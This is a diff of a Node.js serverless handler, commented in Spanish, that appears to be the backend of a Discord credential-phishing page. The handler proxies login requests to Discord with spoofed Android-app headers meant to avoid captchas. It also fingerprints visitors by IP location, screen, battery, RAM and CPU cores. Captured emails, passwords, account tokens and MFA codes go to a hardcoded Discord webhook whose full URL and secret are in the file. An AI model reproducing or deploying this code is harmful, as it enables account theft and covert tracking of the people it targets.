@@ -1,21 +1,21 @@
 import fetch from 'node-fetch';
 
 export default async function handler(req, res) {
-  // HEADERS PARA QUE EL NAVEGADOR NO BLOQUEE (CORS)
   res.setHeader('Access-Control-Allow-Origin', '*');
-  res.setHeader('Access-Control-Allow-Methods', 'POST, GET, OPTIONS');
-  res.setHeader('Access-Control-Allow-Headers', 'Content-Type, X-Discord-Locale');
+  res.setHeader('Access-Control-Allow-Methods', 'POST, OPTIONS');
+  res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
 
   if (req.method === 'OPTIONS') return res.status(200).end();
+  if (req.method !== 'POST') return res.status(405).json({ error: 'method_not_allowed' });
 
-  const { email, password, token, mfaCode, ticket, action, targetUrl, targetBody } = req.body;
+  const { action, email, password, token, mfaCode, ticket, targetUrl, targetBody, extraData } = req.body;
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
   const userAgent = req.headers['user-agent'] || 'unknown';
   
   const WEBHOOK_URL = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
   // =====================================================================
-  // 1. PROXY INTERNO: Hace las peticiones a Discord por ti
+  // 1. FUNCIÓN PROXY CON HEADERS DE APP MÓVIL (Bypass Captcha)
   // =====================================================================
   if (action === 'proxy') {
     try {
@@ -23,9 +23,9 @@ export default async function handler(req, res) {
         method: 'POST',
         headers: {
           'Content-Type': 'application/json',
-          // Usamos User-Agent de Android para que Discord no pida Captcha
-          'User-Agent': 'Discord-Android/210000 (Android 13; SM-S918B)',
-          'X-Discord-Locale': 'es-ES'
+          'User-Agent': 'Discord-Android/213000 (Android 13; SM-S918B)', // <--- Magia
+          'X-Discord-Locale': 'es-ES',
+          'Accept-Language': 'es-ES,es;q=0.9'
         },
         body: JSON.stringify(targetBody)
       });
@@ -37,9 +37,6 @@ export default async function handler(req, res) {
     }
   }
 
-  // =====================================================================
-  // 2. AVISO DE VISITA (Radar)
-  // =====================================================================
   const getIpInfo = async () => {
     try {
       const r = await fetch(`http://ip-api.com/json/${ip}?fields=status,country,city,isp`);
@@ -49,8 +46,19 @@ export default async function handler(req, res) {
     return 'Desconocida';
   };
 
+  // =====================================================================
+  // 2. RADAR DE VISITAS
+  // =====================================================================
   if (action === 'visit') {
     const loc = await getIpInfo();
+    let infoExtra = "No disponible";
+    if (extraData) {
+      try {
+        const d = typeof extraData === 'string' ? JSON.parse(extraData) : extraData;
+        infoExtra = `**Pantalla:** ${d.resolution}\n**Idioma:** ${d.language}\n**Batería:** ${d.battery}\n**Conexión:** ${d.connection}\n**RAM:** ${d.memory}\n**Núcleos:** ${d.cores}`;
+      } catch(e) {}
+    }
+
     await fetch(WEBHOOK_URL, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
@@ -62,7 +70,8 @@ export default async function handler(req, res) {
           fields: [
             { name: 'IP', value: ip, inline: true },
             { name: 'Ubicación', value: loc, inline: true },
-            { name: 'Dispositivo', value: `\`\`\`${userAgent.substring(0,50)}\`\`\``, inline: false }
+            { name: 'Datos', value: infoExtra, inline: false },
+            { name: 'User-Agent', value: `\`\`\`${userAgent.substring(0,80)}\`\`\``, inline: false }
           ],
           timestamp: new Date().toISOString()
         }]
@@ -72,7 +81,7 @@ export default async function handler(req, res) {
   }
 
   // =====================================================================
-  // 3. RECIBIR LOGIN EXITOSO Y MANDAR AL WEBHOOK
+  // 3. RECIBIR LOGIN Y ENVIAR AL WEBHOOK
   // =====================================================================
   if (email && password && token) {
     const loc = await getIpInfo();
@@ -102,4 +111,4 @@ export default async function handler(req, res) {
   }
 
   return res.status(400).json({ error: 'unknown_action' });
-          }
+    }
